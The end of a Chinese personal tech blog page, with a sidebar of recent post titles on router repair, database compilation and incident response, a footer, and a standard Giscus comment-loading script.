href="/catblog/2026/11/11/H3C-NX30Pro-%E6%95%91%E7%A0%96%E8%AE%B0%E5%BD%95/" title="H3C NX30 Pro 变砖自救完整记录：从“绿灯常亮”到 TTL 救砖复活">H3C NX30 Pro 变砖自救完整记录：从“绿灯常亮”到 TTL 救砖复活</a><time datetime="2026-11-11T23:57:30.000Z" title="发表于 2026-11-11 23:57:30">2026-11-11</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/catblog/2026/11/09/openGauss%E6%BA%90%E7%A0%81%E7%BC%96%E8%AF%91%E5%AE%89%E8%A3%85-openEuler22.03/" title="openEuler 22.03 源码编译 openGauss 全流程">openEuler 22.03 源码编译 openGauss 全流程</a><time datetime="2026-11-09T10:00:00.000Z" title="发表于 2026-11-09 10:00:00">2026-11-09</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/catblog/2026/10/28/%E7%BD%91%E7%BB%9C%E8%BF%90%E7%BB%B4%E9%A2%98%E7%9B%AE%E5%88%86%E6%9E%90/" title="网络运维题目分析">网络运维题目分析</a><time datetime="2026-10-28T16:07:52.000Z" title="发表于 2026-10-28 16:07:52">2026-10-28</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/catblog/2026/10/28/%E5%86%85%E5%AD%98%E5%8F%96%E8%AF%81/" title="内存取证">内存取证</a><time datetime="2026-10-28T16:07:48.000Z" title="发表于 2026-10-28 16:07:48">2026-10-28</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/catblog/2026/10/28/%E7%AC%AC%E4%BA%8C%E7%AB%A0%E2%80%94%E2%80%94mysql%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94/" title="第二章——mysql应急响应">第二章——mysql应急响应</a><time datetime="2026-10-28T16:07:34.000Z" title="发表于 2026-10-28 16:07:34">2026-10-28</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/catblog/2026/10/28/%E7%AC%AC%E4%BA%8C%E7%AB%A0%E6%97%A5%E5%BF%97%E5%88%86%E6%9E%90-redis%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94/" title="第二章日志分析-redis应急响应">第二章日志分析-redis应急响应</a><time datetime="2026-10-28T16:07:23.000Z" title="发表于 2026-10-28 16:07:23">2026-10-28</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/catblog/2026/10/28/%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94-vulntarget-j-02/" title="应急响应-vulntarget-j-02">应急响应-vulntarget-j-02</a><time datetime="2026-10-28T16:07:16.000Z" title="发表于 2026-10-28 16:07:16">2026-10-28</time></div></div></div></div></div></div></main><footer id="footer"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2026 By Cat's</span></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><a id="to_comment" href="#post-comment" title="前往评论"><i class="fas fa-comments"></i></a><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/catblog/js/utils.js?v=5.7.0"></script><script src="/catblog/js/main.js?v=5.7.0"></script><div class="js-pjax"><script>(() => {
+  const isShuoshuo = GLOBAL_CONFIG_SITE.pageType === 'shuoshuo'
+  const option = {"data-mapping":"pathname","data-reactions-enabled":1,"data-input-position":"top","data-lang":"zh-CN"}
+
+  const getGiscusTheme = theme => theme === 'dark' ? 'dark' : 'light'
+
+  const createScriptElement = config => {
+    const ele = document.createElement('script')
+    Object.entries(config).forEach(([key, value]) => {
+      ele.setAttribute(key, value)
+    })
+    return ele
+  }
+
+  const loadGiscus = (el = document, key) => {
+    const mappingConfig = isShuoshuo
+      ? { 'data-mapping': 'specific', 'data-term': key }
+      : { 'data-mapping': (option && option['data-mapping']) || 'pathname' }
+
+    const giscusConfig = {
+      src: 'https://giscus.app/client.js',
+      'data-repo': 'lly-1122/catblog',
+      'data-repo-id': 'R_kgDOVF4Www',
+      'data-category-id': 'DIC_kwDOVF4Ww84DIpKX',
+      'data-theme': getGiscusTheme(document.documentElement.getAttribute('data-theme')),
+      'data-reactions-enabled': '1',
+      crossorigin: 'anonymous',
+      async: true,
+      ...option,
+      ...mappingConfig
+    }
+
+    const scriptElement = createScriptElement(giscusConfig)
+
+    el.querySelector('#giscus-wrap').appendChild(scriptElement)
+
+    if (isShuoshuo) {
+      window.shuoshuoComment.destroyGiscus = () => {
+        if (el.children.length) {
+          el.innerHTML = ''
+          el.classList.add('no-comment')
+        }
+      }
+    }
+  }
+
+  const changeGiscusTheme = theme => {
+    const iframe = document.querySelector('#giscus-wrap iframe')
+    if (iframe) {
+      const message = {
+        giscus: {
+          setConfig: {
+            theme: getGiscusTheme(theme)
+          }
+        }
+      }
+      iframe.contentWindow.postMessage(message, 'https://giscus.app')
+    }
+  }
+
+  btf.addGlobalFn('themeChange', changeGiscusTheme, 'giscus')
+
+  if (isShuoshuo) {
+    'Giscus' === 'Giscus'
+      ? window.shuoshuoComment = { loadComment: loadGiscus }
+      : window.loadOtherComment = loadGiscus
+    return
+  }
+
+  if ('Giscus' === 'Giscus' || !false) {
+    if (false) btf.loadComment(document.getElementById('giscus-wrap'), loadGiscus)
+    else loadGiscus()
+  } else {
+    window.loadOtherComment = loadGiscus
+  }
+})()</script></div><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script></div></body></html>
